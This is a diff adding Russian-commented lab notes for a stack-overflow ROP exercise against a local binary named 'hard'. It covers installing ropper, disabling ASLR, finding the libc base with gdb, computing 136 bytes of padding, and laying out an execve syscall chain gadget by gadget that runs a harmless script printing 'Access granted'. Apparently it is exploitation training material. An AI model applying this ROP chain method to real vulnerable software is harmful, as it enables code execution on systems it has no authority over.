@@ -1,0 +1,70 @@
+sudo add-apt-repository ppa:deadsnakes/ppa -y
+sudo apt update
+
+sudo apt install -y python3.11 python3.11-venv python3.11-dev
+python3.11 --version     # должно быть 3.11.x
+
+python3.11 -m venv ~/ropenv
+source ~/ropenv/bin/activate
+
+pip install --upgrade pip
+pip install ropper
+ropper --version    # должна распечатать версию без ошибок
+
+cd ~/workspaces/asm
+    #ropper -f ./hard | head
+ropper -f ./hard > gadgets.txt
+
+ПЕРЕД КАЖДОЙ СЕССИЕЙ
+source ~/ropenv/bin/activate
+
+echo 'alias rop="source ~/ropenv/bin/activate && cd ~/workspaces/asm"' >> ~/.bashrc
+source ~/.bashrc
+
+--------------------------------------
+
+#1
+echo 0 | sudo tee /proc/sys/kernel/randomize_va_space
+cat /proc/sys/kernel/randomize_va_space   # → 0
+
+#2-3
+mkdir -p l5
+printf '#!/usr/bin/python3\nprint("Access granted")\n' > l5/sc.py
+chmod u+x l5/sc.py
+echo -n "/workspaces/asm/l5/sc.py" | wc -c   # → 24 (кратно 8!)
+
+#4
+ldd ./hard
+libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6
+
+#5
+gdb -q -batch -ex 'break main' -ex 'run' -ex 'info proc mappings' ./hard | grep libc
+
+#6
+ropper --chain "execve cmd=/workspaces/asm/l5/sc.py" \
+       -f /lib/x86_64-linux-gnu/libc.so.6 \
+       -I 0x7ffff7da3000 > gen_raw.py
+
+#7
+buffer = byte ptr -80h   →   128 байт
+saved RBP                →   8 байт
+Итого паддинг            →  136 байт
+
+#8
+leave fix
+
+#9-11
+python3 gen_rop.py > payload
+./hard < payload
+# → Access granted
+
+#payload
+[136 байт 'A']  ← паддинг до адреса возврата
+[pop rax; ret] + "/workspa" + [pop rdi; ret] + [адрес W+0x00] + [mov [rdi],rax; ret]
+[pop rax; ret] + "ces/asm/"  + [pop rdi; ret] + [адрес W+0x08] + [mov [rdi],rax; ret]
+[pop rax; ret] + "l5/sc.py"  + [pop rdi; ret] + [адрес W+0x10] + [mov [rdi],rax; ret]
+[pop rdi; ret] + [адрес W]         ← rdi = указатель на "/workspaces/asm/l5/sc.py"
+[pop rsi; ret] + [0]               ← rsi = NULL (argv)
+[xor edx,edx; mov eax,edx; ret]    ← rdx = 0 (envp)
+[pop rax; ret] + [59]              ← rax = 59 (sys_execve)
+[syscall; ret]                     ← запуск скрипта
